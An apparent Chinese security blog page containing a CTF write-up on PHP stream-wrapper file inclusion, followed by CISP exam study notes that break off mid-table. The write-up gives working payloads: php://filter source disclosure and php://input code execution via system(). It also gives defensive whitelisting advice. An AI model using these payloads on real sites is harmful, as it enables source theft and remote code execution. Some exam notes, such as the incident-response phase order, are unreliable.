+<h2 id="一、什么是-PHP-伪协议？"><a href="#一、什么是-PHP-伪协议？" class="headerlink" title="一、什么是 PHP 伪协议？"></a>一、什么是 PHP 伪协议？</h2><p>PHP 带有许多内置的<strong>流包装器（Stream Wrappers）</strong>，即我们常说的“伪协议”。它允许开发者像访问本地文件一样去操作各种不同的数据源（例如网络请求、标准输入输出流、Base64 字符流、压缩包等）。</p>
+<p>在代码中，像 <code>include()</code>, <code>require()</code>, <code>file_get_contents()</code>, <code>file_put_contents()</code> 等文件操作函数，如果传入的参数可控且使用了伪协议，就会触发不一样的逻辑。</p>
+<h3 id="1-1-关键配置项-php-ini"><a href="#1-1-关键配置项-php-ini" class="headerlink" title="1.1 关键配置项 (php.ini)"></a>1.1 关键配置项 (<code>php.ini</code>)</h3><p>伪协议能否生效，很大程度上取决于 PHP 的配置文件 <code>php.ini</code> 中的两个核心参数：</p>
+<ul>
+<li><code>allow_url_fopen</code>：是否允许将 URL 当作文件打开（默认开启 <code>On</code>）。</li>
+<li><code>allow_url_include</code>：是否允许将 URL 作为 <code>include/require</code> 的参数包含（<strong>非常关键</strong>，默认关闭 <code>Off</code>）。</li>
+</ul>
+<h3 id="1-2-常见伪协议一览表"><a href="#1-2-常见伪协议一览表" class="headerlink" title="1.2 常见伪协议一览表"></a>1.2 常见伪协议一览表</h3><div class="table-container">
+<table>
+<thead>
+<tr>
+<th style="text-align:left">伪协议</th>
+<th style="text-align:left">主要作用</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td style="text-align:left"><code>file://</code></td>
+<td style="text-align:left">访问本地文件系统</td>
+</tr>
+<tr>
+<td style="text-align:left"><code>php://filter</code></td>
+<td style="text-align:left">对读取/写入的流进行过滤处理（常用于<strong>读源码</strong>）</td>
+</tr>
+<tr>
+<td style="text-align:left"><code>php://input</code></td>
+<td style="text-align:left">读取 POST 原始数据（常用于<strong>命令执行</strong>）</td>
+</tr>
+<tr>
+<td style="text-align:left"><code>data://</code></td>
+<td style="text-align:left">直接传输数据流（常用于<strong>命令执行</strong>）</td>
+</tr>
+<tr>
+<td style="text-align:left"><code>http://</code><strong> / </strong><code>https://</code></td>
+<td style="text-align:left">远程文件包含（RFI）</td>
+</tr>
+<tr>
+<td style="text-align:left"><code>phar://</code><strong> / </strong><code>zip://</code></td>
+<td style="text-align:left">解压并读取压缩包内的文件</td>
+</tr>
+</tbody>
+</table>
+</div>
+<h2 id="二、核心伪协议深入剖析"><a href="#二、核心伪协议深入剖析" class="headerlink" title="二、核心伪协议深入剖析"></a>二、核心伪协议深入剖析</h2><p>在实际渗透和解题中，使用频率最高的应该是 <code>php://filter</code> 和 <code>php://input</code>。</p>
+<h3 id="2-1-php-filter（读取源码）"><a href="#2-1-php-filter（读取源码）" class="headerlink" title="2.1 php://filter（读取源码）"></a>2.1 <code>php://filter</code>（读取源码）</h3><p><strong>原理</strong>：<code>php://filter</code> 允许在“读取文件内容”与“代码被 PHP 解析”之间插入一个<strong>过滤器（Filter）</strong>。</p>
+<p>如果我们直接用 <code>include(&quot;flag.php&quot;)</code>，PHP 会将 <code>flag.php</code> 里的代码当场<strong>解析并执行</strong>，前端页面只能看到执行结果，拿不到变量 <code>$flag = &quot;xxx&quot;</code> 的源码。但如果使用 <code>php://filter</code> 加载 Base64 过滤器，文件内容就会被转换成 Base64 文本返回，<strong>避免了被 PHP 当作代码执行</strong>。</p>
+<p><strong>通用语法格式</strong>：</p>
+<figure class="highlight http"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">php://filter/[读写模式]=[过滤器名称]/resource=[目标文件]</span><br></pre></td></tr></table></figure>
+<p><strong>常用 Payload</strong>（以 Base64 编码读取 <code>flag.php</code> 为例）：</p>
+<figure class="highlight http"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">php://filter/read=convert.base64-encode/resource=flag.php</span><br></pre></td></tr></table></figure>
+<h3 id="2-2-php-input（任意代码执行）"><a href="#2-2-php-input（任意代码执行）" class="headerlink" title="2.2 php://input（任意代码执行）"></a>2.2 <code>php://input</code>（任意代码执行）</h3><p><strong>原理</strong>：可以读取请求中的 <strong>Raw POST Data（原始 POST 报文主体）</strong>。当它被 <code>include</code> 包含时，POST 请求体里的内容就会被当作 PHP 代码直接执行。</p>
+<p><strong>常用 Payload</strong>：</p>
+<ul>
+<li><strong>请求 URL</strong>：<code>http://target.com/index.php?file=php://input</code></li>
+<li><strong>POST 请求体内容</strong>：</li>
+</ul>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="meta">&lt;?php</span> <span class="title function_ invoke__">system</span>(<span class="string">&#x27;ls&#x27;</span>); <span class="meta">?&gt;</span></span><br></pre></td></tr></table></figure>
+<p><em>(注意：使用此协议需 </em><code>allow_url_include = On</code><em>)</em></p>
+<h2 id="三、-ACTF2020-新生赛-Include"><a href="#三、-ACTF2020-新生赛-Include" class="headerlink" title="三、[ACTF2020 新生赛]Include"></a>三、<code>[ACTF2020 新生赛]Include</code></h2><h3 id="3-1-题目场景与源码分析"><a href="#3-1-题目场景与源码分析" class="headerlink" title="3.1 题目场景与源码分析"></a>3.1 题目场景与源码分析</h3><p>访问题目页面，发现 URL 带有明显的参数：<br><code>http://challenge.site/index.php?file=flag.php</code></p>
+<p>页面只显示了一句类似于 <em>“Can you find flag?”</em> 的提示，并没有直接把 Flag 印在页面上。</p>
+<p>假设后端的代码逻辑如下：</p>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br></pre></td><td class="code"><pre><span class="line"><span class="meta">&lt;?php</span></span><br><span class="line">    <span class="variable">$file</span> = <span class="variable">$_GET</span>[<span class="string">&#x27;file&#x27;</span>];</span><br><span class="line">    <span class="keyword">if</span>(<span class="keyword">isset</span>(<span class="variable">$file</span>))&#123;</span><br><span class="line">        <span class="keyword">include</span>(<span class="variable">$file</span>); <span class="comment">// 存在本地文件包含漏洞</span></span><br><span class="line">    &#125; <span class="keyword">else</span> &#123;</span><br><span class="line">        <span class="keyword">echo</span> <span class="string">&quot;Welcome! Try ?file=flag.php&quot;</span>;</span><br><span class="line">    &#125;</span><br><span class="line"><span class="meta">?&gt;</span></span><br></pre></td></tr></table></figure>
+<p><strong>分析原因</strong>：<code>flag.php</code> 中的源码可能是这样的：</p>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line"><span class="meta">&lt;?php</span></span><br><span class="line">    <span class="variable">$flag</span> = <span class="string">&quot;flag&#123;a1b2c3d4-e5f6-7890-php_pseudo_protocol&#125;&quot;</span>;</span><br><span class="line"><span class="meta">?&gt;</span></span><br></pre></td></tr></table></figure>
+<p>因为变量 <code>$flag</code> 被直接载入内存，并没有被 <code>echo</code> 出来，直接请求 <code>?file=flag.php</code> 页面自然一片空白。</p>
+<h3 id="3-2-构造-Payload-解题"><a href="#3-2-构造-Payload-解题" class="headerlink" title="3.2 构造 Payload 解题"></a>3.2 构造 Payload 解题</h3><p>为了不让 PHP 执行 <code>flag.php</code>，我们需要把它的源码以 Base64 文本形式拿出来。</p>
+<h4 id="第一步：构造-php-filter-协议-URL"><a href="#第一步：构造-php-filter-协议-URL" class="headerlink" title="第一步：构造 php://filter 协议 URL"></a>第一步：构造 <code>php://filter</code> 协议 URL</h4><p>在浏览器参数中输入：</p>
+<figure class="highlight http"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">http://challenge.site/index.php?file=php://filter/read=convert.base64-encode/resource=flag.php</span><br></pre></td></tr></table></figure>
+<h4 id="第二步：获取响应结果"><a href="#第二步：获取响应结果" class="headerlink" title="第二步：获取响应结果"></a>第二步：获取响应结果</h4><p>回车发送请求后，页面上不再是原本的提示，而是渲染出了一串 Base64 编码后的文本：</p>
+<figure class="highlight latex"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">PD9waHAgCiRmbGFnID0gImZsYWd7YTFiMmMzZDQtZTVmNi03ODkwLXBocF9wc2V1ZG9fcHJvdG9jb2x9IjsKPz4=</span><br></pre></td></tr></table></figure>
+<h4 id="第三步：解码拿-Flag"><a href="#第三步：解码拿-Flag" class="headerlink" title="第三步：解码拿 Flag"></a>第三步：解码拿 Flag</h4><p>打开命令行或在线解码工具，对该字符串进行 Base64 解码：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">$ <span class="built_in">echo</span> <span class="string">&quot;PD9waHAgCiRmbGFnID0gImZsYWd7YTFiMmMzZDQtZTVmNi03ODkwLXBocF9wc2V1ZG9fcHJvdG9jb2x9IjsKPz4=&quot;</span> | <span class="built_in">base64</span> -d</span><br></pre></td></tr></table></figure>
+<p><strong>解码结果</strong>：</p>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line"><span class="meta">&lt;?php</span> </span><br><span class="line"><span class="variable">$flag</span> = <span class="string">&quot;flag&#123;a1b2c3d4-e5f6-7890-php_pseudo_protocol&#125;&quot;</span>;</span><br><span class="line"><span class="meta">?&gt;</span></span><br></pre></td></tr></table></figure>
+<p>成功拿到原原本本的 <code>flag.php</code> 源码及 Flag！</p>
+<h2 id="四、开发与防御建议"><a href="#四、开发与防御建议" class="headerlink" title="四、开发与防御建议"></a>四、开发与防御建议</h2><p>从安全角度来看，造成伪协议被恶意利用的根源是<strong>不安全的动态文件包含</strong>。要防止此类漏洞，建议采取以下防御措施：</p>
+<ol>
+<li><strong>禁用敏感配置</strong>：在 <code>php.ini</code> 中确保关闭 <code>allow_url_include = Off</code>。</li>
+<li><strong>白名单映射</strong>：不要直接将用户可控的参数传入 <code>include()</code> / <code>require()</code>，建议采用固定映射字典：</li>
+</ol>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br></pre></td><td class="code"><pre><span class="line"><span class="variable">$allowed_pages</span> = [</span><br><span class="line">    <span class="string">&#x27;home&#x27;</span> =&gt; <span class="string">&#x27;pages/home.php&#x27;</span>,</span><br><span class="line">    <span class="string">&#x27;about&#x27;</span> =&gt; <span class="string">&#x27;pages/about.php&#x27;</span></span><br><span class="line">];</span><br><span class="line"><span class="keyword">if</span> (<span class="keyword">isset</span>(<span class="variable">$allowed_pages</span>[<span class="variable">$page</span>])) &#123;</span><br><span class="line">    <span class="keyword">include</span> <span class="variable">$allowed_pages</span>[<span class="variable">$page</span>];</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+<ol>
+<li><strong>严格过滤输入</strong>：使用 <code>basename()</code> 或禁止 <code>/</code>, <code>\</code>, <code>php://</code>, <code>data://</code> 等特殊字符。</li>
+</ol>
+<h2 id="总结"><a href="#总结" class="headerlink" title="总结"></a>总结</h2><p>PHP 伪协议是 Web 安全很常见的内容。总结起来：</p>
+<ul>
+<li>要读源码，首选 <code>php://filter</code>（配合 Base64 编码）。</li>
+<li>要拿 Shell/执行命令，可考虑 <code>php://input</code> 或 <code>data://</code>（需配合 <code>allow_url_include=On</code>）。</li>
+</ul>
+
+      
+    </div>
+
+    
+    
+    
+
+    <footer class="post-footer">
+        <div class="post-eof"></div>
+      
+    </footer>
+  </article>
+</div>
+
+
+
+
+    
+
+
+<div class="post-block">
+  
+  
+
+  <article itemscope itemtype="http://schema.org/Article" class="post-content" lang="">
+    <link itemprop="mainEntityOfPage" href="https://zyufoye.github.io/2026/07/12/CISP%E8%80%83%E8%AF%95%E9%A2%98%E7%AE%80%E8%AE%B0/">
+
+    <span hidden itemprop="author" itemscope itemtype="http://schema.org/Person">
+      <meta itemprop="image" content="/uploads/kehan.jpg">
+      <meta itemprop="name" content="Aono">
+    </span>
+
+    <span hidden itemprop="publisher" itemscope itemtype="http://schema.org/Organization">
+      <meta itemprop="name" content="Aono Note">
+      <meta itemprop="description" content="专注于网络安全学习与实践的个人博客，记录AI安全、攻防技术、漏洞分析、工具使用与踩坑经验。 不生产知识，只做知识的搬运工。">
+    </span>
+
+    <span hidden itemprop="post" itemscope itemtype="http://schema.org/CreativeWork">
+      <meta itemprop="name" content=" | Aono Note">
+      <meta itemprop="description" content="">
+    </span>
+      <header class="post-header">
+        <h2 class="post-title" itemprop="name headline">
+          <a href="/2026/07/12/CISP%E8%80%83%E8%AF%95%E9%A2%98%E7%AE%80%E8%AE%B0/" class="post-title-link" itemprop="url">CISP考试题简记</a>
+        </h2>
+
+        <div class="post-meta-container">
+          <div class="post-meta">
+    <span class="post-meta-item">
+      <span class="post-meta-item-icon">
+        <i class="far fa-calendar"></i>
+      </span>
+      <span class="post-meta-item-text">发表于</span>
+      
+
+      <time title="创建时间：2026-07-12 09:31:54 / 修改时间：09:35:44" itemprop="dateCreated datePublished" datetime="2026-07-12T09:31:54+08:00">2026-07-12</time>
+    </span>
+    <span class="post-meta-item">
+      <span class="post-meta-item-icon">
+        <i class="far fa-folder"></i>
+      </span>
+      <span class="post-meta-item-text">分类于</span>
+        <span itemprop="about" itemscope itemtype="http://schema.org/Thing">
+          <a href="/categories/CISP/" itemprop="url" rel="index"><span itemprop="name">CISP</span></a>
+        </span>
+    </span>
+
+  
+</div>
+
+        </div>
+      </header>
+
+    
+    
+    
+    <div class="post-body" itemprop="articleBody">
+          <h2 id="一、信息安全保障"><a href="#一、信息安全保障" class="headerlink" title="一、信息安全保障"></a>一、信息安全保障</h2><p>安全保障目的：管理、技术、工程、人员；</p>
+<p>针对信息安全问题，美国已设立中央政府级专门机构；</p>
+<p>PDR：保护、检测、响应；</p>
+<p>P2DR：策略、保护、检测、响应；</p>
+<p>抗抵赖安全服务：数字签名；</p>
+<p>信息安全保障工作原则，不含保护公众利益，维护国家安全，这个是工作目标；</p>
+<p>信息化相关人员不能只基础培训，需要进行更专业的技术培训；</p>
+<p>信息安全保障工作方针和总体要求《国家信息化领导小组关于加强信息安全保障工作的意见》；</p>
+<p>2003年7月27号文发布，标志着我国信息案安全逐步展开和积极推进的态势；</p>
+<p>战略与规划、设计、逻辑设计、实施、管理与运营；</p>
+<p>自主创新是次要的，主要得实现自主可控；</p>
+<p>按照运营平台，恶意代码分为windows、Linux、工控系统；</p>
+<p>信息化发展战略全文6部分15000字，指定并实施了国家信息安全战略；</p>
+<p>加强信息安全保障工作意见：重点保障基础信息网络和重要信息系统安全；</p>
+<p>两份不同的ST可以同时满足同一份PP的要求；</p>
+<p>提高个人隐私意识不属于加强安全保障工作的总体要求；</p>
+<p>信息安全保障原则：立足国情、以我为主、坚持技术与管理并重；</p>
+<p>建立国家信息安全研究中心不是我国信息安全保障的主要内容；</p>
+<p>美国最早将网络安全上升为国家安全战略；</p>
+<p>“国家网络应急中心”是工业和信息化部牵头成立的；</p>
+<p>P2DR更强调控制和对抗，强调系统安全的动态性；</p>
+<p>不用非得和国际接轨，要遵循国内标准；</p>
+<p>信息系统安全保障图：保障要素、生命周期、安全特征；</p>
+<p>上海市卫生与计划生育委员会不属于关键信息基础设施；</p>
+<p>CNCI以风险为核心，三道防线首要任务是降低其网络所面临的风险；</p>
+<p>从内而外，自上而下，端到边界的防护能力；</p>
+<p>安全策略是宏观的原则性要求，描述基本原则即可；</p>
+<p>数据库安全维护不属于安全域的安全架构规划；</p>
+<p>简介和一般模型不是基于IATF模型的简单改进，也不是一味的强调自主性；</p>
+<h2 id="二、网络安全监管"><a href="#二、网络安全监管" class="headerlink" title="二、网络安全监管"></a>二、网络安全监管</h2><p>《中华人民共和国网络安全法（草案）》</p>
+<p>不正当手段获取商业秘密；</p>
+<p>电子签名归签名人所有，不归电子认证服务提供者所有；</p>
+<p>GB/T XXX-200X 推荐性国家标准；</p>
+<p>GB 国标强制标准；</p>
+<p>DB XX/T地方标准；</p>
+<p>GB/Z 国际指导标准；</p>
+<p>信息安全等级保护：重点保障基础网络和重要信息系统安全；</p>
+<p>《信息系统安全保护等级定级指南》</p>
+<p>等保三级：一定程度上涉及国家安全和社会秩序，破坏造成一般损害；</p>
+<p>等保四级：严重损害；</p>
+<p>等保五级：特别严重损害；</p>
+<p>二级以上可以投入使用；</p>
+<p>部委发布的政策性文件，不属于法律文件；</p>
+<p>一级系统只需要向公安机关备案即可，不需要上级或主管部门来测评检查；</p>
+<p>RFC系列标准建设由Internet工程任务组发布（IETF）；</p>
+<p>法律是公开的，内部的规定不能作为法律；</p>
+<p>等保三级系统每1年进行一次等级测评，四级系统每半年测评一次；</p>
+<p>绝密：国际领先；</p>
+<p>我国信息安全人才供不应求；</p>
+<p>国际标准化组织简称ISO；</p>
+<p>加密控制措施、密码策略、加密信息、秘钥管理；</p>
+<p>DDOS攻击会对网络运行安全造成影响；</p>
+<p>安全监控不属于安全管理规定和安全制度；</p>
+<p>全国信息安全标准化技术委员会TC260负责新国标申报的审核；</p>
+<p>《保密法》存储处理国家秘密的计算机信息系统；</p>
+<p>《网络空间安全战略》4个大章节；</p>
+<p>定级、运行维护；定级、等级保护；</p>
+<p>等级保护测评体系建设和开展等级测评工作的通知；</p>
+<p>红黑电源插座；</p>
+<p>《关于加强信息安全保障工作的意见》</p>
+<p>网络安全法包括7章79条；</p>
+<p>SSE-CMM11个，三个、风险过程；</p>
+<p>网络安全法2017年6月1正式实施；</p>
+<p>NIST-SP800-37；</p>
+<h2 id="三、信息安全管理"><a href="#三、信息安全管理" class="headerlink" title="三、信息安全管理"></a>三、信息安全管理</h2><p>协调内外部组织机构风险管理活动属于沟通咨询工作，不属于风险管理的监控审查工作；</p>
+<p>提供工作必须的资源：由管理层提供，而不是信安部门主管；</p>
+<p>ISMS金字塔，一级为安全方针、策略文件；</p>
+<p>监视和评审 即PDCA中的c：check；</p>
+<p>COBIT包含框架、流程描述、控制目标、管理指南和成熟度模型；</p>
+<p>背景建立是根据政策、法律、标准等，而不是经验；</p>
+<p>管理者不需要实施安全风险评估过程；</p>
+<p>管理评审的实施主体由管理者进行选择；</p>
+<p>BS7799-2发展为ISO27001；（BS7799英国）</p>
+<p>ISO17799发展为ISO27002；</p>
+<p>安全产品选择是为了风险处理；</p>
+<p>不存在基于经验的风险评估与管理工具；</p>
+<p>安全方针由高层（决策层）进行定义；</p>
+<p>ISMS不可以与其他管理体系联合形成一体化管理目标；</p>
+<p>规划与建立ISMS不属于常规控制；</p>
+<p>ISO9001是质量体系认证，不是安全体系认证；</p>
+<p>人力资源不包含任用后；</p>
+<p>物理和环境安全与人力资源安全属于不同的安全控制章节；</p>
+<p>风险评估→风险处理；</p>
+<p>“基础是技术，管理是拔高”表述错误，技管并重，三分技术，七分管理正确；</p>
+<p>监控审查和沟通咨询；</p>
+<p>信息安全是通过实施一组合适的控制措施而达到的；</p>
+<p>敏感性和关键性予以分类，分类结果表明了资产的价值；</p>
+<p>网络安全审计不能发现感染得我恶意代码类型及名称；</p>
+<p>实施内部审核属于监视和评审阶段，而不是维护和改进阶段；</p>
+<p>1-7实施，89属于检查阶段；</p>
+<p>信息安全、信息安全控制、基础；</p>
+<p>信息分类：分类指南，信息的标记和资产处理；</p>
+<p>P是Plan规划；</p>
+<h2 id="四、业务连续性"><a href="#四、业务连续性" class="headerlink" title="四、业务连续性"></a>四、业务连续性</h2><p>云上对象存储桶：文件映像处理；</p>
+<p>灾备恢复能力级别有6个；</p>
+<p>电子取证围绕两方面：证据的获取和分析；</p>
+<p>评估事件的影响范围不属于应急相应准备阶段工作；</p>
+<p>灾备工作原则：统筹规划、资源共享、平战结合；</p>
+<p>信息安全事件分为：<strong>有害程序事件、网络攻击事件</strong>、信息破坏事件、信息内容安全事件、设备设施故障、灾害性事件和其他信息安全事件；</p>
+<p>灾备项目需要考虑前期成本和定期演练成本，所以成本提高；</p>
+<p>RPO意味着系统最多能丢失3小时的业务数据；</p>
+<p>完整PDCERF：准备阶段→检测阶段→遏制阶段→跟踪总结阶段→恢复阶段→根除阶段；</p>
+<p>preparation，detection，containment，eradication，recovery，Follewup；</p>
+<p>数据恢复速度方面由快到慢：完全、差异、增量；</p>
+<p>在管理上没有风险意识是最危险的：没有使用灾难计划恢复文档DRP最应引起关注；</p>
+<p>计算机取证，不建议本地恢复日志，会破坏证据；</p>
+<p>校园网整体瘫痪属于一般事件；</p>
+<p>业务连续连续性包含2个控制目标和4个控制措施；</p>
+<p>应急响应：安全事件发生前充分准备，发生后响应处理；</p>
+<p>DAS数据分散、风险分散、存储空间利用率低；</p>
+<p>在标准的分级体系中，级别从高到低一般为：I级（特别重大）、II级（重大）、III级（较大）、IV级（一般）。</p>
+<h2 id="五、安全工程与运营"><a href="#五、安全工程与运营" class="headerlink" title="五、安全工程与运营"></a>五、安全工程与运营</h2><p>项目进度不能随机确定，根据项目范围、成本、质量综合确定；</p>
+<p>系统工程是一种对所有系统都具有普遍意义的科学方法；</p>
+<p>霍尔三维模型是一种系统思想，无法实现严格对应；</p>
+<p>信息安全保障的工程保障要素，保障的是信息系统生命周期的过程安全问题；</p>
+<p>系统安全工程能力成熟度模型SSE-CMM不是面向开发的方法，是面向工程过程质量控制的一套方法；</p>
+<h2 id="六、信息安全评估"><a href="#六、信息安全评估" class="headerlink" title="六、信息安全评估"></a>六、信息安全评估</h2><p>信息安全风险评估以自评估（自查）为主；</p>
+<p>检查评估要由上级管理部门发起，本级单位发起的为自评估；</p>
+<p>风险要素包括：资产、威胁、脆弱性、安全措施，关联《需要保护的资产清单》；</p>
+<p>满足强制保护要求的最低级别：B1；</p>
+<p>EAL评估保障级分7级；</p>
+<p>IATF由美国发布；</p>
+<h2 id="七-信息安全支撑技术"><a href="#七-信息安全支撑技术" class="headerlink" title="七.信息安全支撑技术"></a>七.信息安全支撑技术</h2><p>安全登录会涉及到账号密码为实体所知，智能卡和短信是实体所有；</p>
+<p>令牌是基于实体所有的鉴别方式；</p>
+<p>Kerberos使用对称密码；密钥分发中心不包含客户机；协议需要时钟同步；</p>
+<p>Kerberos三个步骤：1.身份鉴权 2.获得服务许可票据 3.获得服务；</p>
+<p>分组密码算法不同于序列算法；</p>
+<p>序列算法：像一位逐字翻译的翻译官。它把明文（原始信息）拆成一个个独立的字符（通常是位或字节），对每个字符逐个进行加密，生成等长的密文；</p>
+<p>分组算法：像一位整段翻译的翻译官。它先把明文切割成固定长度的大块（比如128位），然后对每一整块数据同时进行复杂的数学变换，生成相同长度的密文块；</p>
+<p>定义主体访问客体的权限叫作CL（Capability能力）。定义客体被主体访问的权限叫ACL（Access Control）；</p>
+<p>BLP模型，军事领域（上层能看到下层，下层能给上层添加，但看不到上层），向下读，向上写；</p>
+<p>Biba模型，完整性保护（不允许向上写，可以向上读；向下写）；</p>
+<p>对于数字证书，一般采用标准：X.509；</p>
+<p>Engmia密码机属于古典密码阶段；</p>
+<p>ACL是基于客体的访问控制（适用人多），CL是基于主体的访问控制（适用人少）；</p>
+<p>Kerberos跨域访问时在本地域进行认证和授权，本地用户向本地TGS请求拿到票据，再发送给需要访问的远程应用服务器，获得验证票据TGT并被授权访问；</p>
+<p>Kerberos认证协议是身份鉴别协议，支持双向认证；</p>
+<p>基于角色的访问控制不是对用户一个一个授权，而是对某个角色或岗位进行授权；</p>
+<p>自主访问控制：针对每个用户指明能够访问的资源，属于CL；</p>
+<p>DES算法密钥长度64bit；</p>
+<p>DSA是一种签名技术，可实现完整性、真实性、认证功能；</p>
+<p>RSA是第一个能同时用于加密和数字签名的算法；</p>
+<p>消息发送者使用自己的私钥进行数字签名；</p>
+<p>MAC需要密钥，哈希不需要密钥；</p>
+<p>1875年贝尔发明电话机，1878年首次长途电话实验；</p>
+<p>DAC的主体权限较容易被更改，不能抵御特洛伊木马的攻击；</p>
+<p>单点登录技术实质是安全凭证在多个系统而不是用户之间传递或共享；</p>
+<p>TACACS+协议分为认证和授权两个过程；</p>
+<p>START包只在一个认证会话开始时使用一个，序列号永远为1；</p>
+<p>ACL文件和文件夹权限与客体关联，文件和文件夹访问权限信息写在客体的文件文件夹属性数据库中；</p>
+<h2 id="八-物理与网络通信安全"><a href="#八-物理与网络通信安全" class="headerlink" title="八.物理与网络通信安全"></a>八.物理与网络通信安全</h2><p>网络层和应用层可以提供保密性、身份鉴别、完整性、抗抵赖和访问控制；</p>
+<p>L2F、PPTP、L2TP均为二层隧道协议，而VTP不是第二层的隧道协议。VTP，VLAN TRUNKING PROTOCOL（VLAN中继协议），是CISCO专用协议，大多数交换机都支持该协议。VTP是一种消息协议，使用第2层帧，在全网的基础上管理VLAN的添加、删除和重命名，以实现VLAN配置的一致性。</p>
+<p>L2F：Layer 2 Forwarding（第二层转发）早期VPN隧道协议，由Cisco提出，用于在PPP链路基础上建立隧道；</p>
+<p>PPTP：Point-to-Point Tunneling Protocol（点对点隧道协议）微软主导的VPN协议，基于PPP，工作在二层；</p>
+<p>L2TP：Layer 2 Tunneling Protocol（第二层隧道协议）L2F和PPTP的结合体，标准化二层隧道协议，用于VPN；</p>
+<p>散热方式为下送风，上回风，侧送风，侧回风；</p>
+<p>WPA与WPA2：WPA是根据IEEE802.11i标准草案制定，WPA2根据802.11i正式标准制定；</p>
+<p>防火墙不能物理隔离，但能逻辑隔离；</p>
+<p>物理安全包括环境安全、设施安全、和传媒介质安全；</p>
+<p>SSL是依附于传输层的，可在会话层、表示层、应用层；</p>
+<p>ZigBee，紫蜂，低速短距离无线网传输协议，信息安全服务：访问控制、数据加密、数据完整性、序列抗重播保护；</p>
+<p>双路供电是防止电力中断，而不是强调供电稳定性；</p>
+<p>UPS中有电子元器件，一样会受到电涌的影响；</p>
+<p>电涌保护器的作用是确保电力供应平稳，UPS更多确保是电力不中断；</p>
+<p>UPS是目前电力防护最主要的技术措施；</p>
+<p>防火墙的访问控制策略不能防病毒。</p>
+<h2 id="九-计算环境安全"><a href="#九-计算环境安全" class="headerlink" title="九.计算环境安全"></a>九.计算环境安全</h2><p>S/MIME是邮件安全协议，不是防火墙技术；</p>
+<p>S/MIME采用非对称密码学机制、支持数字证书、支持用户身份验证和邮件加密；</p>
+<p>NTFS不能兼容Linux的ext文件系统；</p>
+<p>NTFS支持文件加密；</p>
+<p>快速格式化删除存储介质中的保密文件不能防止信息泄露；</p>
+<p>文本文件不具有可执行性，不属于恶意代码传播；</p>
+<p>系统层用户：包括SYSTEM、LOCAL SERVICE等，可以访问注册表中的账号数据；</p>
+<p>安全管理：认证与授权、访问控制与权限管理；</p>
+<p>FAT32不支持EFS加密；</p>
+<p>SSL属于数据传输加密，确保数据的保密性；</p>
+<p>通常是基于IMAP协议客户端来实现邮件的远程管理，而不是SMTP和POP3；</p>
+<p>SMTP和POP3：基于ASCII码，明文传输数据（数据泄露），缺乏严格的用户校验（垃圾邮件）；</p>
+<p>CSRF不是迫使，而是欺骗或诱导；</p>
+<p>Linux中超级用户的权限不可更改，因为他就是操作系统本身的权限；</p>
+<p>先用户user，再组admin；</p>
+<p>Apache目录配置文件：/usr/local/apache/conf/httpd.conf；</p>
+<p>setuid提权提的是文件属主的权限；</p>
+<p>Windows系统采用SID标识用户对文件或文件夹的权限；</p>
+<p>administrator账号可以改名。guest账号可以删除；</p>
+<p>Windows系统服务需要用户权限，但很多服务不需要用户登录就能启动；</p>
+<p>Windows服务可能包括动态链接库，所以不一定是一个独立可执行程序；</p>
+<p>注册表编辑器regedit；</p>
+<p>WinXP SP2开始引入安全中心的概念；</p>
+<p>windows NT提供的分布式安全环境又被称为域 domain；</p>
+<p>打开Windows管理控制台：mmc；</p>
+<p>显示本机各网络端口详情的命令：netstat；</p>
+<p>登录sql server混合模式是指根据已在Windows网络中登录的用户的安全属性，对用户进行身份验证，并决定其是否能够访问数据库；</p>
+<p>搜索引擎：搜索器（抓取或下载原始网页内容）索引器（理解搜索器拿回来的内容，提取关键词）；</p>
+<p>检索器根据用户输入，去索引里找结果，最后向用户显示查询结果；</p>
+<p>通过搜索引擎实现信息泄露挖掘，属于内容安全管理，就是定点挖掘；</p>
+<p>字典攻击：利用用户相关信息去猜测密码；</p>
+<p>仅留下加密后的二进制代码是不可以躲过安全检测的；</p>
+<p>S-1-5-21-1534169462-1651380828-111620651-500，SID以500结尾，表示是administrator账户，501结尾表示内置guest账户；</p>
+<p>S-1-5表示是由WindowsNT颁发的，第四位第一个子颁发机构是21，三个子颁发机构分别是第5、6、7位。</p>
+<h2 id="十-软件安全开发"><a href="#十-软件安全开发" class="headerlink" title="十.软件安全开发"></a>十.软件安全开发</h2><p>STRIDE代表了六大类安全威胁，具体如下：</p>
+<div class="table-container">
+<table>
+<thead>
+<tr>
+<th>威胁类别 (STRIDE)</th>
+<th>核心含义</th>
+<th>简单举例</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>S - 欺骗 (Spoofing)</td>
+<td>攻击者伪装成其他用户或系统</td>
+<td>伪造身份验证令牌来模拟合法用户</td>
+</tr>
+<tr>
+<td>T - 篡改 (Tampering)</td>
+<td>对数据或代码进行未经授权的修改</td>
+<td>修改网络传输中的API请求数据</td>
+</tr>
+<tr>
+<td>R - 否认 (Repudiation)</td>
+<td>用户否认执行了某操作，而系统无法证明其行为</td>
+<td>用户否认下过订单，但审计日志并未记录该操作</td>
+</tr>
+<tr>
+<td>I - 信息泄露 (Information Disclosure)</td>
+<td>将敏感信息暴露给未授权的实体</td>
+<td>API返回了比用户所需更多的数据字段</td>
+</tr>
+<tr>
